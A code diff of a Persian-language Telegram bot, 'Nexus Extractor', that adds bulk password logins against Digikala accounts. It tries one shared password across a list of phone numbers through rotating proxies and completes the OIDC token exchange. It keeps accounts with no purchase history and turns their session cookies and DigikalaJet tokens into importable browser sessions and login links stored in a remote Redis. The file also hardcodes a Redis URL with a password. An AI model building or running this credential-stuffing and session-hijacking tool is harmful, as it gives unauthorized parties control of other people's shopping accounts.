@@ -1,31 +1,28 @@
 """
-🚀 Nexus Extractor - PRO TELEGRAM BOT & WEB GATEWAY (STABLE & TESTED)
+🚀 Nexus Extractor - PRO TELEGRAM BOT & WEB GATEWAY (PASSWORD LOGIN + BULK PHONES + SET PASSWORD)
 """
-import os
+import base64
+import hashlib
+import html
+import io
 import json
 import logging
-import secrets
-import uuid
+import os
 import random
-import urllib.parse
 import re
-import time
-import io
-import html
+import secrets
 import threading
-import urllib3
-import hashlib
-import base64
+import time
+import urllib.parse
+import uuid
 from datetime import datetime
 
-# ماژول‌های شبکه و وب
-import requests
-from bs4 import BeautifulSoup
-from aiohttp import web
 import redis
-
-# ماژول ربات تلگرام
+import requests
 import telebot
+import urllib3
+from aiohttp import web
+from bs4 import BeautifulSoup
 from telebot import types
 
 # غیرفعال کردن هشدارهای SSL
@@ -36,12 +33,13 @@ TOKEN = os.environ.get("TELEGRAM_BOT_TOKEN", "")
 admin_ids_env = os.environ.get("ADMIN_IDS", "123456789")
 ADMIN_IDS = [int(x.strip()) for x in admin_ids_env.split(",") if x.strip().isdigit()]
 
-WEBHOOK_URL = os.environ.get("WEBHOOK_URL", "https://your-domain.com").rstrip('/')
+WEBHOOK_URL = os.environ.get("WEBHOOK_URL", "https://your-domain.com").rstrip("/")
 PORT = int(os.environ.get("PORT", "8080"))
 REDIS_URL = os.environ.get(
     "REDIS_URL",
-    "redis://default:DWYgsUKwUJTjTMQpasIEHBYVPEMMhoPt@altaria.proxy.rlwy.net:22748"
+    "redis://default:DWYgsUKwUJTjTMQpasIEHBYVPEMMhoPt@altaria.proxy.rlwy.net:22748",
 )
+DEFAULT_PASSWORD = os.environ.get("DEFAULT_DIGIKALA_PASSWORD", "")
 
 APP_SECRET_HEADER = "JetApp-Secure-Client"
 JET_API_BASE = "https://api.digikalajet.ir"
@@ -54,48 +52,97 @@ try:
         REDIS_URL,
         decode_responses=True,
         socket_connect_timeout=5,
-        socket_timeout=5
+        socket_timeout=5,
     )
 except Exception as e:
     logging.error(f"Redis Init Error: {e}")
     redis_client = None
 
 bot = telebot.TeleBot(TOKEN)
-logging.basicConfig(format='%(asctime)s - %(message)s', level=logging.INFO)
+logging.basicConfig(format="%(asctime)s - %(message)s", level=logging.INFO)
 
 # حافظه موقت ربات
 user_data = {}
 user_proxies = {}
+user_passwords = {}
+
+BTN_CLEAN = "📦 دریافت حساب‌های بدون سفارش"
+BTN_STATS = "📊 آمار لینک‌های ساخته شده"
+BTN_PROXY = "🌐 تنظیم پروکسی"
+BTN_PASSWORD = "🔐 تنظیم رمز عبور"
+BTN_BULK_PHONES = "📋 لاگین دسته‌ای لیست شماره‌ها"
+BTN_ADMIN = "⚙️ پنل مدیریت"
 
 MENU_BUTTONS = {
-    "📦 دریافت حساب‌های بدون سفارش",
-    "📊 آمار لینک‌های ساخته شده",
-    "🌐 تنظیم پروکسی",
-    "⚙️ پنل مدیریت",
+    BTN_CLEAN,
+    BTN_STATS,
+    BTN_PROXY,
+    BTN_PASSWORD,
+    BTN_BULK_PHONES,
+    BTN_ADMIN,
 }
 
 
 # ================= Helper Functions =================
 def generate_pkce():
     verifier = secrets.token_urlsafe(64)
-    hashed = hashlib.sha256(verifier.encode('ascii')).digest()
-    challenge = base64.urlsafe_b64encode(hashed).decode('ascii').rstrip('=')
+    hashed = hashlib.sha256(verifier.encode("ascii")).digest()
+    challenge = base64.urlsafe_b64encode(hashed).decode("ascii").rstrip("=")
     return verifier, challenge
 
 
 def normalize_digits(text):
     """تبدیل اعداد فارسی و عربی به انگلیسی"""
-    p2e = str.maketrans('۰۱۲۳۴۵۶۷۸۹٠١٢٣٤٥٦٧٨٩', '01234567890123456789')
+    p2e = str.maketrans("۰۱۲۳۴۵۶۷۸۹٠١٢٣٤٥٦٧٨٩", "01234567890123456789")
     return text.translate(p2e).strip()
 
 
 def format_proxy(p_str):
     p_str = p_str.strip()
-    if not p_str or p_str.startswith('#'):
+    if not p_str or p_str.startswith("#"):
         return None
-    if not re.match(r'^(http|https|socks4|socks5)://', p_str):
+    if not re.match(r"^(http|https|socks4|socks5)://", p_str):
         p_str = f"http://{p_str}"
     return p_str
+
+
+def get_user_password(chat_id):
+    if chat_id in user_passwords and user_passwords[chat_id]:
+        return user_passwords[chat_id]
+    if redis_client:
+        try:
+            val = redis_client.get(f"jet:password:{chat_id}")
+            if val:
+                user_passwords[chat_id] = val
+                return val
+        except Exception:
+            pass
+    return DEFAULT_PASSWORD
+
+
+def set_user_password(chat_id, password):
+    user_passwords[chat_id] = password
+    if redis_client:
+        try:
+            if password:
+                redis_client.set(f"jet:password:{chat_id}", password)
+            else:
+                redis_client.delete(f"jet:password:{chat_id}")
+        except Exception as e:
+            logging.error(f"Redis Password Save Error: {e}")
+
+
+def extract_phone_list(raw_text):
+    """استخراج شماره‌های موبایل ۱۱ رقمی معتبر بدون تکرار"""
+    phones = []
+    seen = set()
+    for token in re.split(r"[\s,،;|]+", raw_text or ""):
+        norm = normalize_digits(token)
+        if norm.startswith("09") and len(norm) == 11 and norm.isdigit():
+            if norm not in seen:
+                seen.add(norm)
+                phones.append(norm)
+    return phones
 
 
 def extract_hidden_inputs(form):
@@ -103,10 +150,10 @@ def extract_hidden_inputs(form):
     payload = {}
     if not form:
         return payload
-    for inp in form.find_all('input', {'type': 'hidden'}):
-        name = inp.get('name')
+    for inp in form.find_all("input", {"type": "hidden"}):
+        name = inp.get("name")
         if name:
-            payload[name] = inp.get('value', '')
+            payload[name] = inp.get("value", "")
     return payload
 
 
@@ -115,10 +162,10 @@ def extract_all_form_inputs(form):
     payload = {}
     if not form:
         return payload
-    for inp in form.find_all('input'):
-        name = inp.get('name')
+    for inp in form.find_all("input"):
+        name = inp.get("name")
         if name:
-            payload[name] = inp.get('value', '')
+            payload[name] = inp.get("value", "")
     return payload
 
 
@@ -130,22 +177,22 @@ def extract_auth_code_from_url(url_str):
     for part in (parsed.fragment, parsed.query):
         if part:
             qs = urllib.parse.parse_qs(part)
-            if 'code' in qs and qs['code']:
-                return qs['code'][0]
-    match = re.search(r'(?:^|[?&#])code=([^&#"\'\s<>]+)', url_str)
+            if "code" in qs and qs["code"]:
+                return qs["code"][0]
+    match = re.search(r"(?:^|[?&#])code=([^&#\"'\s<>]+)", url_str)
     return urllib.parse.unquote(match.group(1)) if match else None
 
 
 def extract_html_error(html_text):
     """استخراج پیام خطای صفحه Keycloak در صورت عدم ورود موفق"""
     try:
-        soup = BeautifulSoup(html_text, 'html.parser')
+        soup = BeautifulSoup(html_text, "html.parser")
         for selector in (
-            '.kc-feedback-text',
-            '.alert-error',
+            ".kc-feedback-text",
+            ".alert-error",
             '[id*="error"]',
             '[class*="error"]',
-            '.input-error',
+            ".input-error",
         ):
             el = soup.select_one(selector)
             if el and el.get_text(strip=True):
@@ -156,17 +203,70 @@ def extract_html_error(html_text):
         return ""
 
 
+def follow_oidc_redirects_for_code(session, initial_res, logs):
+    """دنبال کردن ریدایرکت‌های HTTP و فرم‌های خودکار JS تا دریافت auth_code"""
+    auth_code = None
+    curr_res = initial_res
+    for hop in range(6):
+        loc = curr_res.headers.get("Location")
+        if loc:
+            logs.append(f"↪️ Redirect #{hop + 1}: {loc[:120]}")
+            auth_code = extract_auth_code_from_url(loc)
+            if auth_code:
+                break
+            next_url = urllib.parse.urljoin(curr_res.url, loc)
+            curr_res = session.get(next_url, allow_redirects=False, timeout=12)
+            logs.append(f"▶️ Follow Redirect #{hop + 1} | Status: {curr_res.status_code}")
+            continue
+
+        if curr_res.status_code == 200:
+            soup_step = BeautifulSoup(curr_res.text, "html.parser")
+            auto_form = soup_step.find("form", {"id": "auto-submit-form"})
+            if not auto_form and ".submit()" in curr_res.text:
+                auto_form = soup_step.find("form")
+
+            if auto_form and auto_form.get("action"):
+                auto_action = urllib.parse.urljoin(
+                    curr_res.url,
+                    auto_form.get("action").replace("&amp;", "&"),
+                )
+                auto_method = (auto_form.get("method") or "post").lower()
+                auto_payload = extract_all_form_inputs(auto_form)
+                session.headers.update({"Referer": curr_res.url})
+                if auto_method == "get":
+                    curr_res = session.get(auto_action, params=auto_payload, allow_redirects=False, timeout=12)
+                else:
+                    curr_res = session.post(auto_action, data=auto_payload, allow_redirects=False, timeout=12)
+                logs.append(f"↪️ Auto-Submit Form #{hop + 1} ({auto_method.upper()}) | Status: {curr_res.status_code}")
+                continue
+
+        break
+
+    if not auth_code:
+        auth_code = extract_auth_code_from_url(curr_res.url)
+
+    if not auth_code and curr_res.status_code == 200:
+        sso_match = re.search(r'sso-redirect[^"\'\s<>]+', curr_res.text)
+        if sso_match:
+            auth_code = extract_auth_code_from_url(sso_match.group(0))
+
+    return auth_code, curr_res
+
+
 def get_main_keyboard(is_admin=False):
     markup = types.ReplyKeyboardMarkup(resize_keyboard=True, row_width=2)
-    btn_clean = types.KeyboardButton("📦 دریافت حساب‌های بدون سفارش")
-    btn_stats = types.KeyboardButton("📊 آمار لینک‌های ساخته شده")
-    btn_proxy = types.KeyboardButton("🌐 تنظیم پروکسی")
+    btn_clean = types.KeyboardButton(BTN_CLEAN)
+    btn_stats = types.KeyboardButton(BTN_STATS)
+    btn_proxy = types.KeyboardButton(BTN_PROXY)
+    btn_pw = types.KeyboardButton(BTN_PASSWORD)
+    btn_bulk = types.KeyboardButton(BTN_BULK_PHONES)
+    markup.add(btn_clean, btn_stats)
+    markup.add(btn_pw, btn_bulk)
     if is_admin:
-        btn_admin = types.KeyboardButton("⚙️ پنل مدیریت")
-        markup.add(btn_clean, btn_stats)
+        btn_admin = types.KeyboardButton(BTN_ADMIN)
         markup.add(btn_proxy, btn_admin)
     else:
-        markup.add(btn_clean, btn_stats, btn_proxy)
+        markup.add(btn_proxy)
     return markup
 
 
@@ -174,6 +274,8 @@ def get_admin_inline_markup():
     markup = types.InlineKeyboardMarkup(row_width=1)
     markup.add(
         types.InlineKeyboardButton("📊 بروزرسانی آمار لینک‌ها", callback_data="adm_stats"),
+        types.InlineKeyboardButton("🔐 تنظیم رمز عبور", callback_data="adm_set_password"),
+        types.InlineKeyboardButton("📋 لاگین دسته‌ای لیست شماره‌ها", callback_data="adm_bulk_phones"),
         types.InlineKeyboardButton("🔗 دریافت فایل لینک‌های ساخته شده", callback_data="adm_export_links"),
         types.InlineKeyboardButton("📦 دریافت فایل حساب‌های بدون سفارش", callback_data="adm_export_clean"),
         types.InlineKeyboardButton("🌐 تنظیم پروکسی", callback_data="adm_set_proxy"),
@@ -191,6 +293,7 @@ def get_link_stats(chat_id=None):
         "skipped_ordered_counter": 0,
         "clean_file_count": 0,
         "proxy_count": len(user_proxies.get(chat_id, [])) if chat_id else 0,
+        "has_password": bool(get_user_password(chat_id)) if chat_id else bool(DEFAULT_PASSWORD),
     }
 
     if os.path.exists(CLEAN_ACCOUNTS_FILE):
@@ -219,9 +322,11 @@ def get_link_stats(chat_id=None):
 def format_stats_message(chat_id=None):
     s = get_link_stats(chat_id)
     redis_status = "🟢 متصل" if s["redis_ok"] else "🔴 قطع"
+    pw_status = "✅ تنظیم شده" if s["has_password"] else "❌ تنظیم نشده"
     return (
         "📊 <b>آمار لینک‌ها و وضعیت سیستم Nexus</b>\n\n"
         f"• وضعیت دیتابیس Redis: {redis_status}\n"
+        f"• وضعیت رمز عبور: {pw_status}\n"
         f"• لینک‌های سالم ذخیره‌شده: <b>{s['bulk_links']}</b>\n"
         f"• سشن‌های فعال فعلی: <b>{s['active_sessions']}</b>\n"
         f"• کل لینک‌های ساخته‌شده (ثبت‌شده): <b>{s['total_created_counter']}</b>\n"
@@ -240,33 +345,319 @@ def send_final_file(chat_id, status_message, logs, extracted_data=None, is_admin
             report_text += "\n\n====== [ اطلاعات خروجی ] ======\n"
             report_text += json.dumps(extracted_data, ensure_ascii=False, indent=4)
 
-        file_obj = io.BytesIO(report_text.encode('utf-8'))
+        file_obj = io.BytesIO(report_text.encode("utf-8"))
         file_obj.name = f"Nexus_Report_{int(time.time())}.txt"
         bot.send_document(chat_id, file_obj, caption="📄 فایل لاگ و دیتای نشست")
     except Exception as e:
         bot.send_message(chat_id, f"❌ خطا در ارسال فایل لاگ: {str(e)}")
 
 
+def finalize_authenticated_session(chat_id, phone, session, verifier, redirect_uri, auth_code, logs, is_admin=True):
+    """تبادل auth_code با توکن، استعلام سوابق خرید و ذخیره اکانت بدون سفارش"""
+    token_data = {
+        "code": auth_code,
+        "grant_type": "authorization_code",
+        "client_id": "digikala-web-public",
+        "redirect_uri": redirect_uri,
+        "code_verifier": verifier,
+    }
+    res_token = session.post(
+        "https://auth.digikala.com/realms/dk-group/protocol/openid-connect/token",
+        data=token_data,
+        timeout=12,
+    )
+    logs.append(f"◀️ Token Exchange | Status: {res_token.status_code}")
+
+    if res_token.status_code != 200:
+        logs.append(f"❌ Token Error Body: {res_token.text[:400]}")
+        send_final_file(chat_id, "❌ خطا در دریافت توکن نهایی از سرور دیجی‌کالا.", logs, is_admin=is_admin)
+        return
+
+    tokens = res_token.json()
+    access_token = tokens.get("access_token")
+    refresh_token = tokens.get("refresh_token")
+
+    session.cookies.set("Digikala:User:Token:v2", access_token, domain=".api.digikala.com", path="/", secure=True)
+    if refresh_token:
+        session.cookies.set("Digikala:User:Refresh:Token:v2", refresh_token, domain=".api.digikala.com", path="/v1/user/", secure=True)
+
+    total_orders, jet_token, jet_refresh = check_purchase_history(session, access_token, logs)
+
+    if total_orders is None:
+        logs.append("⛔ به دلیل خطا در بررسی سابقه خرید، اکانت ذخیره نشد.")
+        send_final_file(
+            chat_id,
+            "⚠️ ورود انجام شد اما بررسی سابقه خرید با خطا مواجه شد؛ بنابراین برای اطمینان این اکانت ذخیره نشد.",
+            logs,
+            is_admin=is_admin,
+        )
+        return
+
+    if total_orders > 0:
+        logs.append(f"🚫 اکانت دارای {total_orders} سفارش است -> ذخیره نشد.")
+        if redis_client:
+            try:
+                redis_client.incr("jet:stats:skipped_ordered")
+            except Exception:
+                pass
+        send_final_file(
+            chat_id,
+            f"🚫 این اکانت دارای {total_orders} سابقه خرید است و طبق تنظیمات ذخیره نشد.",
+            logs,
+            is_admin=is_admin,
+        )
+        return
+
+    extension_cookies = []
+    for cookie in session.cookies:
+        extension_cookies.append({
+            "domain": cookie.domain,
+            "hostOnly": not cookie.domain.startswith("."),
+            "httpOnly": "HttpOnly" in cookie._rest if cookie._rest else False,
+            "name": cookie.name,
+            "path": cookie.path,
+            "sameSite": "lax",
+            "secure": cookie.secure or True,
+            "session": cookie.expires is None,
+            "storeId": "0",
+            "value": cookie.value,
+            "expirationDate": int(time.time()) + (30 * 24 * 60 * 60),
+        })
+
+    origins = []
+    if jet_token:
+        dknow_user = {"token": jet_token}
+        if jet_refresh:
+            dknow_user["refreshToken"] = jet_refresh
+        origins.append({
+            "origin": "https://www.digikalajet.com",
+            "localStorage": [
+                {
+                    "name": "persist:DKNow",
+                    "value": json.dumps(
+                        {"user": json.dumps(dknow_user, ensure_ascii=False)},
+                        ensure_ascii=False,
+                    ),
+                }
+            ],
+        })
+
+    final_json = {"cookies": extension_cookies, "origins": origins}
+    final_json_str = json.dumps(final_json, ensure_ascii=False)
+    session_token = secrets.token_urlsafe(14)
+    generated_link = f"{WEBHOOK_URL}/auth/{session_token}"
+
+    if redis_client:
+        try:
+            pipe = redis_client.pipeline()
+            pipe.setex(f"jet_session:{session_token}", 30 * 24 * 3600, final_json_str)
+            pipe.hset("jet:session_backups", session_token, final_json_str)
+            record = {
+                "phone": phone,
+                "token": session_token,
+                "name": "کاربر دیجی‌کالا",
+                "created_at": datetime.now().strftime("%Y-%m-%d %H:%M:%S"),
+                "data": final_json,
+            }
+            pipe.hset("jet:bulk_accounts", phone, json.dumps(record, ensure_ascii=False))
+            pipe.incr("jet:stats:created_links")
+            pipe.execute()
+            order_status_text = f"✅ اکانت بدون سفارش (0 خرید) است و ذخیره شد.\n🔗 لینک ورود: {generated_link}"
+        except Exception as e:
+            logs.append(f"❌ خطای ردیس: {e}")
+            order_status_text = "⚠️ اکانت بدون سفارش است اما ذخیره در ردیس با خطا مواجه شد."
+    else:
+        order_status_text = "⚠️ اکانت بدون سفارش است (ردیس متصل نیست)."
+
+    try:
+        with open(CLEAN_ACCOUNTS_FILE, "a", encoding="utf-8") as f:
+            f.write(f"{json.dumps({'phone': phone, 'link': generated_link, 'data': final_json}, ensure_ascii=False)}\n")
+    except Exception:
+        pass
+
+    payload = {
+        "phone": phone,
+        "name": "کاربر دیجی‌کالا",
+        "orders_count": 0,
+        "link": generated_link,
+        "data": final_json,
+    }
+    final_message = f"✅ ورود موفقیت‌آمیز بود!\n\n🛍 {order_status_text}\n\nفایل دیتای کاربر در حال ارسال است..."
+    send_final_file(chat_id, final_message, logs, payload, is_admin=is_admin)
+
+
+def run_single_password_check(phone, password, proxies, logs):
+    """اجرای یک چرخه ورود با رمز عبور و بررسی سابقه خرید برای یک شماره"""
+    session = requests.Session()
+    if proxies:
+        proxy_url = random.choice(proxies)
+        session.proxies = {"http": proxy_url, "https": proxy_url}
+        logs.append(f"[{phone}] 🌐 Proxy: {proxy_url}")
+
+    session.headers.update({
+        "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
+        "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8",
+        "Accept-Language": "fa,en-US;q=0.7,en;q=0.3",
+        "Referer": "https://www.digikala.com/",
+    })
+
+    verifier, challenge = generate_pkce()
+    nonce = secrets.token_urlsafe(16)
+    state = secrets.token_urlsafe(16)
+    redirect_uri = "https://www.digikala.com/sso-redirect/?back-url=%2Fprofile%2F"
+
+    auth_url = (
+        "https://auth.digikala.com/realms/dk-group/protocol/openid-connect/auth"
+        f"?client_id=digikala-web-public&redirect_uri={urllib.parse.quote(redirect_uri)}"
+        f"&response_mode=fragment&response_type=code&scope=openid&nonce={nonce}&state={state}"
+        f"&code_challenge={challenge}&code_challenge_method=S256"
+    )
+
+    res = session.get(auth_url, timeout=12)
+    if res.status_code != 200:
+        return "error", f"خطای دریافت صفحه احراز هویت (HTTP {res.status_code})", None
+
+    soup = BeautifulSoup(res.text, "html.parser")
+    form = soup.find("form")
+    if not form or not form.get("action"):
+        return "error", "فرم شماره موبایل یافت نشد", None
+
+    action_url = urllib.parse.urljoin(res.url, form.get("action").replace("&amp;", "&"))
+    phone_payload = extract_hidden_inputs(form)
+    phone_payload.update({"username": phone, "rememberMe": "on"})
+    session.headers.update({"Referer": res.url})
+    res = session.post(action_url, data=phone_payload, timeout=12)
+
+    soup = BeautifulSoup(res.text, "html.parser")
+    form_pw = soup.find("form", {"id": "dk-form-login"}) or soup.find("form")
+    pw_input = soup.find("input", {"name": "password"}) or soup.find("input", {"type": "password"})
+
+    if not form_pw or not pw_input or not form_pw.get("action"):
+        return "no_password_form", "فرم رمز عبور نمایش داده نشد (احتمالاً نیاز به OTP دارد)", None
+
+    pw_action = urllib.parse.urljoin(res.url, form_pw.get("action").replace("&amp;", "&"))
+    pw_payload = extract_all_form_inputs(form_pw)
+    pw_payload[pw_input.get("name") or "password"] = password
+    session.headers.update({"Referer": res.url})
+    pw_res = session.post(pw_action, data=pw_payload, allow_redirects=False, timeout=12)
+
+    auth_code, curr_res = follow_oidc_redirects_for_code(session, pw_res, logs)
+    if not auth_code:
+        err_txt = extract_html_error(curr_res.text) if curr_res.status_code == 200 else f"HTTP {curr_res.status_code}"
+        return "auth_failed", err_txt or "رمز اشتباه یا کد OIDC دریافت نشد", None
+
+    token_data = {
+        "code": auth_code,
+        "grant_type": "authorization_code",
+        "client_id": "digikala-web-public",
+        "redirect_uri": redirect_uri,
+        "code_verifier": verifier,
+    }
+    res_token = session.post(
+        "https://auth.digikala.com/realms/dk-group/protocol/openid-connect/token",
+        data=token_data,
+        timeout=12,
+    )
+    if res_token.status_code != 200:
+        return "error", f"خطا در دریافت توکن (HTTP {res_token.status_code})", None
+
+    tokens = res_token.json()
+    access_token = tokens.get("access_token")
+    refresh_token = tokens.get("refresh_token")
+    if not access_token:
+        return "error", "access_token خالی بود", None
+
+    session.cookies.set("Digikala:User:Token:v2", access_token, domain=".api.digikala.com", path="/", secure=True)
+    if refresh_token:
+        session.cookies.set("Digikala:User:Refresh:Token:v2", refresh_token, domain=".api.digikala.com", path="/v1/user/", secure=True)
+
+    total_orders, jet_token, jet_refresh = check_purchase_history(session, access_token, logs)
+    if total_orders is None:
+        return "error", "خطا در استعلام سابقه خرید", None
+    if total_orders > 0:
+        return "ordered", f"دارای {total_orders} سفارش", None
+
+    extension_cookies = [
+        {
+            "domain": c.domain,
+            "hostOnly": not c.domain.startswith("."),
+            "httpOnly": "HttpOnly" in c._rest if c._rest else False,
+            "name": c.name,
+            "path": c.path,
+            "sameSite": "lax",
+            "secure": c.secure or True,
+            "session": c.expires is None,
+            "storeId": "0",
+            "value": c.value,
+            "expirationDate": int(time.time()) + (30 * 24 * 60 * 60),
+        }
+        for c in session.cookies
+    ]
+
+    origins = []
+    if jet_token:
+        dknow_user = {"token": jet_token}
+        if jet_refresh:
+            dknow_user["refreshToken"] = jet_refresh
+        origins.append({
+            "origin": "https://www.digikalajet.com",
+            "localStorage": [
+                {
+                    "name": "persist:DKNow",
+                    "value": json.dumps({"user": json.dumps(dknow_user, ensure_ascii=False)}, ensure_ascii=False),
+                }
+            ],
+        })
+
+    final_json = {"cookies": extension_cookies, "origins": origins}
+    final_json_str = json.dumps(final_json, ensure_ascii=False)
+    session_token = secrets.token_urlsafe(14)
+    generated_link = f"{WEBHOOK_URL}/auth/{session_token}"
+
+    if redis_client:
+        pipe = redis_client.pipeline()
+        pipe.setex(f"jet_session:{session_token}", 30 * 24 * 3600, final_json_str)
+        pipe.hset("jet:session_backups", session_token, final_json_str)
+        record = {
+            "phone": phone,
+            "token": session_token,
+            "name": "کاربر دیجی‌کالا",
+            "created_at": datetime.now().strftime("%Y-%m-%d %H:%M:%S"),
+            "data": final_json,
+        }
+        pipe.hset("jet:bulk_accounts", phone, json.dumps(record, ensure_ascii=False))
+        pipe.incr("jet:stats:created_links")
+        pipe.execute()
+
+    try:
+        with open(CLEAN_ACCOUNTS_FILE, "a", encoding="utf-8") as f:
+            f.write(f"{json.dumps({'phone': phone, 'link': generated_link, 'data': final_json}, ensure_ascii=False)}\n")
+    except Exception:
+        pass
+
+    return "clean", generated_link, final_json
+
+
 def build_jet_headers(jet_token=None):
     """ساخت هدرهای استاندارد دیجی‌کالاجت مطابق jet_cleaner.py"""
-    cid = 'FINGERPRINTV2-' + uuid.uuid4().hex
+    cid = "FINGERPRINTV2-" + uuid.uuid4().hex
     hdrs = {
-        'Accept': 'application/json, text/plain, */*',
-        'X-Request-UUID': str(uuid.uuid4()),
-        'ClientId': cid,
-        'clientid-v2': cid,
-        'ClientOs': 'Android',
-        'Client': 'mobile',
-        'platform-sso-disable-prod': '1',
-        'session': f"{uuid.uuid4()}-V3*{int(time.time())}",
-        'app-id': JET_APP_ID,
-        'Content-Type': 'application/json',
-        'User-Agent': 'Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/137.0.0.0 Mobile Safari/537.36',
-        'Origin': 'https://www.digikalajet.com',
-        'Referer': 'https://www.digikalajet.com/',
+        "Accept": "application/json, text/plain, */*",
+        "X-Request-UUID": str(uuid.uuid4()),
+        "ClientId": cid,
+        "clientid-v2": cid,
+        "ClientOs": "Android",
+        "Client": "mobile",
+        "platform-sso-disable-prod": "1",
+        "session": f"{uuid.uuid4()}-V3*{int(time.time())}",
+        "app-id": JET_APP_ID,
+        "Content-Type": "application/json",
+        "User-Agent": "Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/137.0.0.0 Mobile Safari/537.36",
+        "Origin": "https://www.digikalajet.com",
+        "Referer": "https://www.digikalajet.com/",
     }
     if jet_token:
-        hdrs['Authorization'] = jet_token
+        hdrs["Authorization"] = jet_token
     return hdrs
 
 
@@ -274,9 +665,9 @@ def count_orders_payload(payload):
     """تعداد کل سفارش‌ها با هر وضعیتی (تحویل‌شده، در جریان یا لغوشده) مطابق jet_cleaner.py"""
     if not isinstance(payload, dict):
         return 0
-    data_obj = payload.get('data') or {}
-    total = (data_obj.get('pager') or {}).get('total_items', 0) or 0
-    orders = data_obj.get('orders') or {}
+    data_obj = payload.get("data") or {}
+    total = (data_obj.get("pager") or {}).get("total_items", 0) or 0
+    orders = data_obj.get("orders") or {}
     if isinstance(orders, dict):
         total = max(total, sum(len(b) for b in orders.values() if isinstance(b, list)))
     return total
@@ -287,9 +678,9 @@ def extract_sa_token_from_url(url_str):
         return None
     parsed = urllib.parse.urlparse(url_str)
     qs = urllib.parse.parse_qs(parsed.query)
-    if 'sa_token' in qs and qs['sa_token']:
-        return qs['sa_token'][0]
-    match = re.search(r'(?:^|[?&#])sa_token=([^&#"\'\s<>]+)', url_str)
+    if "sa_token" in qs and qs["sa_token"]:
+        return qs["sa_token"][0]
+    match = re.search(r"(?:^|[?&#])sa_token=([^&#\"'\s<>]+)", url_str)
     return urllib.parse.unquote(match.group(1)) if match else None
 
 
@@ -317,7 +708,7 @@ def check_purchase_history(session, dk_token, logs):
             allow_redirects=False,
             timeout=12,
         )
-        sa_token = extract_sa_token_from_url(res_sa.headers.get('Location'))
+        sa_token = extract_sa_token_from_url(res_sa.headers.get("Location"))
 
         if not sa_token:
             res_sa_redirect = session.get(
@@ -333,7 +724,6 @@ def check_purchase_history(session, dk_token, logs):
             logs.append(f"❌ خطا در دریافت SA_TOKEN | Status: {res_sa.status_code}")
             return None, None, None
 
-        # لاگین در API جت با هدرهای صحیح jet_cleaner.py
         jet_headers = build_jet_headers()
         res_jet = None
         for attempt in range(3):
@@ -356,15 +746,14 @@ def check_purchase_history(session, dk_token, logs):
             return None, None, None
 
         jet_json = res_jet.json()
-        jet_data = jet_json.get('data') or {}
-        jet_token = jet_data.get('token')
-        jet_refresh = jet_data.get('refresh_token') or jet_data.get('refreshToken')
+        jet_data = jet_json.get("data") or {}
+        jet_token = jet_data.get("token")
+        jet_refresh = jet_data.get("refresh_token") or jet_data.get("refreshToken")
 
         if not jet_token:
             logs.append("❌ توکن نهایی جت یافت نشد.")
             return None, None, None
 
-        # دریافت لیست سفارش‌ها با منطق jet_cleaner.py (شامل تلاش مجدد و refresh در 401/402)
         def fetch_orders(tok):
             last_code, last_payload = None, {}
             for _ in range(3):
@@ -383,29 +772,29 @@ def check_purchase_history(session, dk_token, logs):
             return last_code, last_payload
 
         code, payload = fetch_orders(jet_token)
-        api_status = payload.get('status') if isinstance(payload, dict) else None
+        api_status = payload.get("status") if isinstance(payload, dict) else None
 
         if (code in (401, 402) or api_status in (401, 402)) and jet_refresh:
             logs.append("⚠️ توکن جت نیاز به بروزرسانی داشت، در حال refresh...")
             try:
                 r_ref = session.post(
                     f"{JET_API_BASE}/user/refresh-token/?ch=jj",
-                    headers={'User-Agent': 'Mozilla/5.0', 'Content-Type': 'application/json'},
+                    headers={"User-Agent": "Mozilla/5.0", "Content-Type": "application/json"},
                     json={"refresh_token": jet_refresh, "token": jet_token},
                     timeout=20,
                 )
                 if r_ref.status_code == 200:
                     ref_json = r_ref.json()
-                    pay = ref_json.get('data') if isinstance(ref_json, dict) else None
+                    pay = ref_json.get("data") if isinstance(ref_json, dict) else None
                     if not isinstance(pay, dict):
                         pay = ref_json if isinstance(ref_json, dict) else {}
-                    new_tok = pay.get('token')
-                    new_ref = pay.get('refresh_token') or pay.get('refreshToken') or jet_refresh
+                    new_tok = pay.get("token")
+                    new_ref = pay.get("refresh_token") or pay.get("refreshToken") or jet_refresh
                     if new_tok:
                         jet_token = new_tok
                         jet_refresh = new_ref
                         code, payload = fetch_orders(jet_token)
-                        api_status = payload.get('status') if isinstance(payload, dict) else None
+                        api_status = payload.get("status") if isinstance(payload, dict) else None
             except Exception as ref_err:
                 logs.append(f"⚠️ خطا در refresh توکن جت: {ref_err}")
 
@@ -422,7 +811,7 @@ def check_purchase_history(session, dk_token, logs):
 
 
 # ================= Telegram Handlers =================
-@bot.message_handler(commands=['start', 'help', 'admin'])
+@bot.message_handler(commands=["start", "help", "admin"])
 def send_welcome(message):
     if message.from_user.id not in ADMIN_IDS:
         return
@@ -436,12 +825,12 @@ def send_welcome(message):
     )
     bot.send_message(
         chat_id,
-        "📱 برای شروع استخراج، شماره موبایل (مثلاً 09123456789) را ارسال کنید یا از دکمه‌های زیر استفاده کنید:",
+        "📱 برای استخراج تکی شماره موبایل را بفرستید، یا برای بررسی لیست با رمز از دکمه‌ها استفاده کنید:",
         reply_markup=get_main_keyboard(is_admin=True),
     )
 
 
-@bot.message_handler(func=lambda m: m.text == "⚙️ پنل مدیریت")
+@bot.message_handler(func=lambda m: m.text == BTN_ADMIN)
 def open_admin_panel(message):
     if message.from_user.id not in ADMIN_IDS:
         return
@@ -454,7 +843,7 @@ def open_admin_panel(message):
     )
 
 
-@bot.message_handler(func=lambda m: m.text == "📊 آمار لینک‌های ساخته شده")
+@bot.message_handler(func=lambda m: m.text == BTN_STATS)
 def show_stats_handler(message):
     if message.from_user.id not in ADMIN_IDS:
         return
@@ -464,6 +853,147 @@ def show_stats_handler(message):
         reply_markup=get_main_keyboard(is_admin=True),
         parse_mode="HTML",
     )
+
+
+@bot.message_handler(func=lambda m: m.text == BTN_PASSWORD or m.text == "/password")
+def setup_password_handler(message):
+    if message.from_user.id not in ADMIN_IDS:
+        return
+    cur_pw = get_user_password(message.chat.id)
+    cur_state = "✅ تنظیم شده" if cur_pw else "❌ تنظیم نشده"
+    msg_text = (
+        f"🔐 <b>تنظیم رمز عبور:</b>\n"
